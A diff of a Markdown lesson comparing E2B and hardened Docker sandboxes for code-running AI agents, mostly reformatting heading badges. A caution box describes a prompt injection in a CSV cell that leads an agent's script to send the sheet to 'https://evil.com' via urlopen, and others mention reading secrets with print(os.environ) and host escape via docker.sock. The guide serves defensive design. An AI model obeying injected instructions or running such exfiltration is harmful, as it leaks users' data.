@@ -10,7 +10,7 @@
 ---
 
 > [!NOTE]
-> ### 📖 $\color{#0D47A1}{\textsf{Scope Badge: `[OPTIONAL — Mandatory Awareness]`}}$
+> ### 📖 $\color{#0D47A1}\textsf{Scope Badge:}$ `[OPTIONAL — Mandatory Awareness]`
 > Per the Road Map, **understanding why agents need sandboxes and comparing E2B vs. Hardened Docker is mandatory architect awareness**. Fast Track learners can read this lesson carefully in 20 minutes and move straight to `Lesson 02 (Human-in-the-Loop Design)`. Invest a hands-on afternoon with `e2b_code_interpreter` only if you are actively building Data Analysis or Coding Agents!
 
 ---
@@ -211,7 +211,7 @@ Know the clean **3-tier decision ladder** for any interview or design review:
 
 ## ⚖️ $\Large\color{#00695C}\blacksquare\space\color{#00838F}{\textsf{Variations and When to Use (E2B vs. Hardened Docker)}}$
 
-| $\color{#4A148C}\textsf{\textbf{Dimension}}$ | $\color{#2E7D32}\textsf{\textbf{E2B Code Interpreter}}$ | $\color{#0D47A1}\textsf{\textbf{Hardened Docker (`docker run`)}}$ |
+| $\color{#4A148C}\textsf{\textbf{Dimension}}$ | $\color{#2E7D32}\textsf{\textbf{E2B Code Interpreter}}$ | $\color{#0D47A1}\textsf{\textbf{Hardened Docker (}}$`docker run`$\color{#0D47A1}\textsf{\textbf{)}}$ |
 | :--- | :--- | :--- |
 | **Isolation Boundary** | Hardware-virtualized **Firecracker microVM** (separate kernel) | Shared host Linux kernel (stronger with `--runtime=runsc` gVisor) |
 | **Startup Latency** | ~150 ms warm microVM boot | ~500 ms – 2,000 ms fresh container spin-up |
@@ -237,19 +237,19 @@ Know the clean **3-tier decision ladder** for any interview or design review:
 ### $\large\color{#B71C1C}\blacktriangleright\space\color{#D32F2F}{\textsf{2. Silent Production Failure Modes (Zero Exceptions, Catastrophic Breaches)}}$
 
 > [!CAUTION]
-> ### ⚠️ $\color{#B71C1C}{\textsf{SILENT TRAP 1: Leaving `allow_internet_access=True` (E2B Default!)}}$
+> ### ⚠️ $\color{#B71C1C}\textsf{SILENT TRAP 1: Leaving}$ `allow_internet_access=True` $\color{#B71C1C}\textsf{(E2B Default!)}$
 > Calling `Sandbox.create()` with zero network arguments leaves **outbound internet access enabled by default**! A prompt injection hidden inside a CSV cell (`"=cmd|..."` or hidden text) can tell the LLM's Python script to `urllib.request.urlopen("https://evil.com", data=csv_bytes)` — exfiltrating sensitive financial sheets silently with zero errors! **Fix:** Always pass `allow_internet_access=False` (or explicit `network` allowlists) unless package downloading is strictly required.
 
 > [!CAUTION]
-> ### ⚠️ $\color{#B71C1C}{\textsf{SILENT TRAP 2: Passing API Keys Into `Sandbox.create(envs=...)`}}$
+> ### ⚠️ $\color{#B71C1C}\textsf{SILENT TRAP 2: Passing API Keys Into}$ `Sandbox.create(envs=...)`
 > Putting `OPENAI_API_KEY` or `DATABASE_URL` into the sandbox's environment variables throws zero errors — yet any generated Python script running inside that sandbox can execute `print(os.environ)` and read every secret! **Fix:** Never pass host secrets into code-execution sandboxes (use E2B egress proxy `Secret` placeholders only when strictly necessary).
 
 > [!CAUTION]
-> ### ⚠️ $\color{#B71C1C}{\textsf{SILENT TRAP 3: Mounting `/var/run/docker.sock` Into Your Agent Backend}}$
+> ### ⚠️ $\color{#B71C1C}\textsf{SILENT TRAP 3: Mounting}$ `/var/run/docker.sock` $\color{#B71C1C}\textsf{Into Your Agent Backend}$
 > Letting your FastAPI container call `docker run` by mounting the host's `/var/run/docker.sock` grants **root-equivalent host control** to the FastAPI process. If any separate SSRF or code flaw touches that API container, attackers escape to root on the host! Isolate Docker code runners onto dedicated non-privileged worker nodes.
 
 > [!WARNING]
-> ### ⚠️ $\color{#D84315}{\textsf{SILENT TRAP 4: Omitting `--pids-limit` or Leaving Paused E2B Sandboxes Unkilled}}$
+> ### ⚠️ $\color{#D84315}\textsf{SILENT TRAP 4: Omitting}$ `--pids-limit` $\color{#D84315}\textsf{or Leaving Paused E2B Sandboxes Unkilled}$
 > In Docker, omitting `--pids-limit 64` lets a 2-line Python fork bomb freeze the host machine; in E2B, calling `sandbox.pause()` halts auto-TTL timers, so forgotten paused sandboxes accumulate storage bills quietly unless tracked and explicitly `.kill()`ed!
 
 ---
